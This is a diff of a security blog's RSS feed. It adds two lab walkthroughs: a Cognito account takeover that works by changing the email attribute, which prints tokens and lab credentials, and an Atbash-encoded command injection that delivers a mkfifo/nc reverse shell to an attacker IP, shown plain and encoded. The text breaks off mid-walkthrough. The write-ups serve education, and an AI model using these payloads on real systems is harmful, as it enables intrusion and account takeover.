@@ -1,211 +1,709 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Web on Null Blog</title>
     <link>https://nvru.github.io/tags/web/</link>
     <description>Recent content in Web on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Mon, 06 Jul 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/web/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Fri, 04 Dec 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/web/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>Incognito - Walkthrough</title>
+      <link>https://nvru.github.io/walkthrough/hsm/incognito/</link>
+      <pubDate>Fri, 04 Dec 2026 00:00:00 +0000</pubDate>
+      <guid>https://nvru.github.io/walkthrough/hsm/incognito/</guid>
+      <description>Walkthrough for the Incognito lab (Easy Web / AWS Cognito).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>OS:</strong> Web</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>Target:</strong> <code>http://incognito-travel-frontend-854813113079.s3-website-us-east-1.amazonaws.com</code></li>
+</ul>
+<p>The objective was to enumerate the web application, review its authentication flow, and assess whether an authenticated user could escalate their privileges within the identity provider.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="the-website">The Website</h3>
+<p>After waiting a while, the site finally loaded successfully.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/hsm/incognito/01.png"></p>
+<h3 id="about-page">About Page</h3>
+<p>While reviewing the <strong>About</strong> page, I found an email address belonging to the application administrator.</p>
+<ul>
+<li><strong>URL:</strong> <code>http://incognito-travel-frontend-854813113079.s3-website-us-east-1.amazonaws.com/#about</code></li>
+</ul>
+<p><img alt="About page" loading="lazy" src="/images/hsm/incognito/03.png"></p>
+<h3 id="source-review">Source Review</h3>
+<p>Checking the page source revealed that the application uses <strong>AWS Cognito</strong>, an Amazon Web Services service that handles user authentication and identity management for applications.</p>
+<p><img alt="Source using Cognito" loading="lazy" src="/images/hsm/incognito/04.png"></p>
+<p>This suggested that if valid credentials were obtained, Cognito tokens could potentially be abused depending on how the user pool was configured.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>I registered a new account using the discovered email format.</p>
+<ul>
+<li><strong>Email:</strong> <code>nvru@hacksmarter.hsm</code></li>
+<li><strong>Password:</strong> <code>Password123!</code></li>
+</ul>
+<p><img alt="Account registration" loading="lazy" src="/images/hsm/incognito/05.png"></p>
+<p>The login was successful.</p>
+<p><img alt="Successful login" loading="lazy" src="/images/hsm/incognito/06.png"></p>
+<p>There was nothing useful visible on the authenticated dashboard, so I checked the browser local storage.</p>
+<h3 id="token-extraction">Token Extraction</h3>
+<p>Local storage contained the Cognito ID and access tokens.</p>
+<p><img alt="Tokens in local storage" loading="lazy" src="/images/hsm/incognito/07.png"></p>
+<h4 id="id-token">ID Token</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>id_token:eyJraWQiOiJGMStsVGZzN2IzK2VjYkV5WGJYd2VqU2hsSGZjak9mdzdLSmltTlJqMUNNPSIsImFsZyI6IlJTMjU2In0.eyJzdWIiOiJlNDg4ODQ3OC1iMDMxLTcwMDAtZGNmOS0wMGE5MTZjZDc0YzkiLCJhbXIiOlsicHdkIl0sImlzcyI6Imh0dHBzOi8vY29nbml0by1pZHAudXMtZWFzdC0xLmFtYXpvbmF3cy5jb20vdXMtZWFzdC0xX3FoTjJTd1BmOCIsImNvZ25pdG86dXNlcm5hbWUiOiJlNDg4ODQ3OC1iMDMxLTcwMDAtZGNmOS0wMGE5MTZjZDc0YzkiLCJvcmlnaW5fanRpIjoiMWE1ZjE0MjktODg5My00NGQzLTk0ZjMtNDU1YTliNjJlYzY2IiwiYXVkIjoiNWhmMWJqcTJtMWJ1MWY2MXRsbmRybTRkNWwiLCJhY3IiOiJ1cm46Y29nbml0bzpsb2E6MSIsImV2ZW50X2lkIjoiNGQ5NjU4NWQtMjhjMy00N2JkLTgxMTktMmVlMDc4NDk0MmQzIiwidG9rZW5fdXNlIjoiaWQiLCJhdXRoX3RpbWUiOjE3OTYzNjUyNjksImV4cCI6MTc5NjM2ODg2OSwiaWF0IjoxNzk2MzY1MjY5LCJqdGkiOiI0YTY1YjNjYi1iMTU4LTRkNDctYTM0Ny1iNWY5MjYxMjkwZjEiLCJlbWFpbCI6Im52cnVAaGFja3NtYXJ0ZXIuaHNtIn0.NTHj5l3-qestAVSGyblr5tw9Dx16-eul969Xraj4r1BUZKhFQS3bk1WpdsYb-mLQj4oPK9L9lysrIVrgcCmtlpRl4XIDxsjeY0A0Yaix5V9AbLZM13nHsFANmDheEzjjrAFbJIh946TXUekPWHskY8PRnsXjKMrLgWiqMldIj27xXcTIBOfL6jnVOWOj-fyeh7F3svqHRQJ8L8_BP8mvBhEuFXBSwZn-2u2Tfvyx1dGtET06Fr98YdkKUKUHdndy00rxSEygIW6y6cv-4Sjt2ITyA6fvi32VImkOhOngDuMI5OvBoelBOIWu6i2VDbUOQrY6wtxbSaMojr25dgWWUg
+</span></span></code></pre></div><h4 id="access-token">Access Token</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>token:eyJraWQiOiJjR2FKZHE3RTJlMUtEL0VYaks2Mmg5MFpUTW9La0oyZE0xNE1zN1RNWk9FPSIsImFsZyI6IlJTMjU2In0.eyJzdWIiOiJlNDg4ODQ3OC1iMDMxLTcwMDAtZGNmOS0wMGE5MTZjZDc0YzkiLCJhbXIiOlsicHdkIl0sImlzcyI6Imh0dHBzOi8vY29nbml0by1pZHAudXMtZWFzdC0xLmFtYXpvbmF3cy5jb20vdXMtZWFzdC0xX3FoTjJTd1BmOCIsImNsaWVudF9pZCI6IjVoZjFianEybTFidTFmNjF0bG5kcm00ZDVsIiwib3JpZ2luX2p0aSI6IjFhNWYxNDI5LTg4OTMtNDRkMy05NGYzLTQ1NWE5YjYyZWM2NiIsImFjciI6InVybjpjb2duaXRvOmxvYToxIiwiZXZlbnRfaWQiOiI0ZDk2NTg1ZC0yOGMzLTQ3YmQtODExOS0yZWUwNzg0OTQyZDMiLCJ0b2tlbl91c2UiOiJhY2Nlc3MiLCJzY29wZSI6ImF3cy5jb2duaXRvLnNpZ25pbi51c2VyLmFkbWluIiwiYXV0aF90aW1lIjoxNzk2MzY1MjY5LCJleHAiOjE3OTYzNjg4NjksImlhdCI6MTc5NjM2NTI2OSwianRpIjoiN2MwZjdhYTItNDZjNS00NjRlLTkwOTctMTE4Nzg3MWY0MzIwIiwidXNlcm5hbWUiOiJlNDg4ODQ3OC1iMDMxLTcwMDAtZGNmOS0wMGE5MTZjZDc0YzkifQ.pVKYhmDwe6OrdWQJ3hnS4sD4teaWTFOeXo_IIkclOHq30C5aOC2MLNJAuBQCMjxHpKomk66LA-RYH1X-pg6tjBvfQ0h2W4kpeyIO0gNzjV_if_2RlzZc5QckEoKTuw7AIsU3V786ZGpIjOYp1RYBLpy9oqqzbSGqhpOC5UyCS9fNJS2914cvtuGv3EACWuEk-Ukju_w3e3EdIvfz4VGn0G9Q1vgF-iFePNAc2KIfsMYOpBdrUAzj_VZtRP7YWbpWcHBy02ZRWKnGCNj8qMgxRLRnidfL_fpIYIvdkuryInwbCI4UCCfgrRB_lzvMfL6Ljm7c40wOnrnbqkB_BfSACw
+</span></span></code></pre></div><p>I exported the access token for use with the AWS CLI.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>export TOKEN<span style="color:#f92672">=</span>eyJraWQiOiJjR2FKZHE3RTJlMUtEL0VYaks2Mmg5MFpUTW9La0oyZE0xNE1zN1RNWk9FPSIsImFsZyI6IlJTMjU2In0.eyJzdWIiOiJlNDg4ODQ3OC1iMDMxLTcwMDAtZGNmOS0wMGE5MTZjZDc0YzkiLCJhbXIiOlsicHdkIl0sImlzcyI6Imh0dHBzOi8vY29nbml0by1pZHAudXMtZWFzdC0xLmFtYXpvbmF3cy5jb20vdXMtZWFzdC0xX3FoTjJTd1BmOCIsImNsaWVudF9pZCI6IjVoZjFianEybTFidTFmNjF0bG5kcm00ZDVsIiwib3JpZ2luX2p0aSI6IjFhNWYxNDI5LTg4OTMtNDRkMy05NGYzLTQ1NWE5YjYyZWM2NiIsImFjciI6InVybjpjb2duaXRvOmxvYToxIiwiZXZlbnRfaWQiOiI0ZDk2NTg1ZC0yOGMzLTQ3YmQtODExOS0yZWUwNzg0OTQyZDMiLCJ0b2tlbl91c2UiOiJhY2Nlc3MiLCJzY29wZSI6ImF3cy5jb2duaXRvLnNpZ25pbi51c2VyLmFkbWluIiwiYXV0aF90aW1lIjoxNzk2MzY1MjY5LCJleHAiOjE3OTYzNjg4NjksImlhdCI6MTc5NjM2NTI2OSwianRpIjoiN2MwZjdhYTItNDZjNS00NjRlLTkwOTctMTE4Nzg3MWY0MzIwIiwidXNlcm5hbWUiOiJlNDg4ODQ3OC1iMDMxLTcwMDAtZGNmOS0wMGE5MTZjZDc0YzkifQ.pVKYhmDwe6OrdWQJ3hnS4sD4teaWTFOeXo_IIkclOHq30C5aOC2MLNJAuBQCMjxHpKomk66LA-RYH1X-pg6tjBvfQ0h2W4kpeyIO0gNzjV_if_2RlzZc5QckEoKTuw7AIsU3V786ZGpIjOYp1RYBLpy9oqqzbSGqhpOC5UyCS9fNJS2914cvtuGv3EACWuEk-Ukju_w3e3EdIvfz4VGn0G9Q1vgF-iFePNAc2KIfsMYOpBdrUAzj_VZtRP7YWbpWcHBy02ZRWKnGCNj8qMgxRLRnidfL_fpIYIvdkuryInwbCI4UCCfgrRB_lzvMfL6Ljm7c40wOnrnbqkB_BfSACw
+</span></span></code></pre></div><hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="enumerating-the-current-user">Enumerating the Current User</h3>
+<p>Using the access token, I queried my Cognito user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws cognito-idp get-user --region us-east-1 --access-token $TOKEN | jq
+</span></span></code></pre></div><p><img alt="Get user" loading="lazy" src="/images/hsm/incognito/08.png"></p>
+<h3 id="updating-the-email-attribute">Updating the Email Attribute</h3>
+<p>The token carried the <code>aws.cognito.signin.user.admin</code> scope, which allows a user to manage their own attributes. I changed my email to the admin email discovered on the About page.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws cognito-idp update-user-attributes --region us-east-1 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --access-token $TOKEN <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --user-attributes Name<span style="color:#f92672">=</span>email,Value<span style="color:#f92672">=</span>Cory@hacksmarter.hsm | jq
+</span></span></code></pre></div><p><img alt="Update user attributes" loading="lazy" src="/images/hsm/incognito/09.png"></p>
+<p>I confirmed the email attribute had changed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws cognito-idp get-user --region us-east-1 --access-token $TOKEN | jq
+</span></span></code></pre></div><p><img alt="Email changed" loading="lazy" src="/images/hsm/incognito/10.png"></p>
+<h3 id="admin-access">Admin Access</h3>
+<p>With the email now set to the administrator&rsquo;s address, I logged in with my original password.</p>
+<ul>
+<li><strong>Email:</strong> <code>Cory@hacksmarter.hsm</code></li>
+<li><strong>Password:</strong> <code>Password123!</code></li>
+</ul>
+<p>The login succeeded and the application treated the account as the administrator.</p>
+<p><img alt="Logged in as admin" loading="lazy" src="/images/hsm/incognito/11.png"></p>
+<hr>
+<h2 id="tools">Tools</h2>
+<table>
+	<thead>
+			<tr>
+					<th>Distro</th>
+					<th>Install</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Void</td>
+					<td><code>sudo xbps-install -S aws-cli jq</code></td>
+			</tr>
+			<tr>
+					<td>Arch</td>
+					<td><code>sudo pacman -S aws-cli-v2 jq</code></td>
+			</tr>
+			<tr>
+					<td>Debian family (Kali, Parrot, etc.)</td>
+					<td><code>sudo apt install -y awscli jq</code></td>
+			</tr>
+			<tr>
+					<td>Fedora</td>
+					<td><code>sudo dnf install -y awscli2 jq</code></td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>nvru@hacksmarter.hsm:Password123!
+</span></span><span style="display:flex;"><span>Cory@hacksmarter.hsm:Password123!
+</span></span></code></pre></div><h2 id="summary">Summary</h2>
+<p>The application trusted the Cognito <code>email</code> attribute for identity and authorization. Because an authenticated user was allowed to update that attribute through their access token, changing it to an existing admin email resulted in account takeover. Sensitive attributes should be restricted or require verification before changes are accepted.</p>
+]]></content:encoded>
+    </item>
     <item>
       <title>Translator - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/translator/</link>
       <pubDate>Mon, 06 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/translator/</guid>
-      
-      <description>&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/translator/vm.png&#34; alt=&#34;Translator VM&#34;&gt;&lt;/p&gt;
-&lt;h2 id=&#34;target-information&#34;&gt;Target Information&lt;/h2&gt;
-&lt;table&gt;
-	&lt;thead&gt;
-			&lt;tr&gt;
-					&lt;th&gt;Role&lt;/th&gt;
-					&lt;th&gt;IP Address&lt;/th&gt;
-			&lt;/tr&gt;
-	&lt;/thead&gt;
-	&lt;tbody&gt;
-			&lt;tr&gt;
-					&lt;td&gt;Attacker&lt;/td&gt;
-					&lt;td&gt;&lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/td&gt;
-			&lt;/tr&gt;
-			&lt;tr&gt;
-					&lt;td&gt;Machine&lt;/td&gt;
-					&lt;td&gt;&lt;code&gt;10.10.10.13&lt;/code&gt;&lt;/td&gt;
-			&lt;/tr&gt;
-	&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.13 -- -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.10.10.13:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.10.10.13:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;[~] Starting Script(s)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;[&amp;gt;] Running script &amp;#34;nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -oA nmap/rust&amp;#34; on ip 10.10.10.13
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;hr&gt;
-&lt;h3 id=&#34;nmap&#34;&gt;Nmap&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap -sSCV -A -p22,80 -oA nmap/22_80 --min-rate&lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt;&lt;span style=&#34;color:#ae81ff&#34;&gt;1000&lt;/span&gt; 10.10.10.13
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results-1&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   3072 08:cf:50:b2:4f:41:43:c4:66:56:ce:96:b9:04:8c:77 (RSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 40:b7:11:24:76:59:cd:e0:79:db:71:d1:39:29:d5:45 (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  256 44:64:ba:b8:52:4f:ca:00:dd:3e:c3:28:71:6f:77:76 (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    nginx 1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Site doesn&amp;#39;t have a title (text/html)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: nginx/1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two TCP ports are exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Translator machine.</description>
+      <content:encoded><![CDATA[<p><img alt="Translator VM" loading="lazy" src="/images/hmv/translator/vm.png"></p>
+<h2 id="target-information">Target Information</h2>
+<table>
+	<thead>
+			<tr>
+					<th>Role</th>
+					<th>IP Address</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Attacker</td>
+					<td><code>10.10.10.2</code></td>
+			</tr>
+			<tr>
+					<td>Machine</td>
+					<td><code>10.10.10.13</code></td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.13 -- -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.10.10.13:22
+</span></span><span style="display:flex;"><span>Open 10.10.10.13:80
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>[~] Starting Script(s)
+</span></span><span style="display:flex;"><span>[&gt;] Running script &#34;nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -oA nmap/rust&#34; on ip 10.10.10.13
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT   STATE SERVICE REASON
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack
+</span></span></code></pre></div><hr>
+<h3 id="nmap">Nmap</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sSCV -A -p22,80 -oA nmap/22_80 --min-rate<span style="color:#f92672">=</span><span style="color:#ae81ff">1000</span> 10.10.10.13
+</span></span></code></pre></div><h4 id="results-1">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5 (protocol 2.0)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   3072 08:cf:50:b2:4f:41:43:c4:66:56:ce:96:b9:04:8c:77 (RSA)
+</span></span><span style="display:flex;"><span>|   256 40:b7:11:24:76:59:cd:e0:79:db:71:d1:39:29:d5:45 (ECDSA)
+</span></span><span style="display:flex;"><span>|_  256 44:64:ba:b8:52:4f:ca:00:dd:3e:c3:28:71:6f:77:76 (ED25519)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    nginx 1.18.0
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn&#39;t have a title (text/html)
+</span></span><span style="display:flex;"><span>|_http-server-header: nginx/1.18.0
+</span></span></code></pre></div><p>Only two TCP ports are exposed:</p>
+<ul>
+<li><strong>22</strong> - OpenSSH</li>
+<li><strong>80</strong> - HTTP (nginx)</li>
+</ul>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="http-port-80">HTTP (Port 80)</h2>
+<p>Browsing to the web server reveals a simple page containing a text input field.</p>
+<p><img alt="HTTP Form" loading="lazy" src="/images/hmv/translator/http.png"></p>
+<p><img alt="Curl " loading="lazy" src="/images/hmv/translator/send_hello.png"></p>
+<p>When entering the string:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hello
+</span></span></code></pre></div><p>the application returns:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>svool
+</span></span></code></pre></div><p><img alt="Cyber Chef" loading="lazy" src="/images/hmv/translator/cyber_chef.png"></p>
+<ul>
+<li><code>https://gchq.github.io/CyberChef/</code></li>
+</ul>
+<p>Initially I attempted to identify the encoding using CyberChef, but no automatic detection succeeded. After testing several classical ciphers, the output was identified as the <strong>Atbash cipher</strong>.</p>
+<hr>
+<h2 id="command-injection">Command Injection</h2>
+<p>Since the application appeared to process user input on the backend, I tested for command injection.</p>
+<p>Simple payloads did not produce visible output. However, the absence of output does not necessarily mean the application is not vulnerable, so I tested several reverse shell payloads.</p>
+<p>The standard Bash reverse shell failed, but the classic <strong>mkfifo + nc</strong> payload successfully established a reverse shell.</p>
+<p>Because the application translates the supplied input using the <strong>Atbash cipher</strong> before processing it, the payload must first be encoded with Atbash. The server then decodes it back to the original command and executes it.</p>
+<p><img alt="Reverse Shell" loading="lazy" src="/images/hmv/translator/rev_shell_web.png"></p>
+<h3 id="original-payload">Original Payload</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2&gt;&amp;1|nc 10.10.10.2 <span style="color:#ae81ff">9001</span> &gt;/tmp/f
+</span></span></code></pre></div><h3 id="atbash-encoded-payload">Atbash-Encoded Payload</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>in /gnk/u;npurul /gnk/u;xzg /gnk/u|hs -r 2&gt;&amp;1|mx 10.10.10.2 <span style="color:#ae81ff">9001</span> &gt;/gnk/u
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>After stabilizing the shell, I checked the current user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>A password was required, so I continued enumerating the web directory.</p>
+<p>Inside <code>/var/www/html</code> I discovered a strangely named file.</p>
+<p><img alt="Web Directory" loading="lazy" src="/images/hmv/translator/file_www.png"></p>
+<p>The filename was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hvxivg
+</span></span></code></pre></div><p>Its contents were:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Mb kzhhdliw rh zbfie3w4
+</span></span></code></pre></div><p>Because the web application itself uses the Atbash cipher, I decoded both the filename and the file contents.</p>
+<p>Filename:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hvxivg
+</span></span></code></pre></div><p>↓</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>secret
+</span></span></code></pre></div><p>Contents:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Mb kzhhdliw rh zbfie3w4
+</span></span></code></pre></div><p>↓</p>
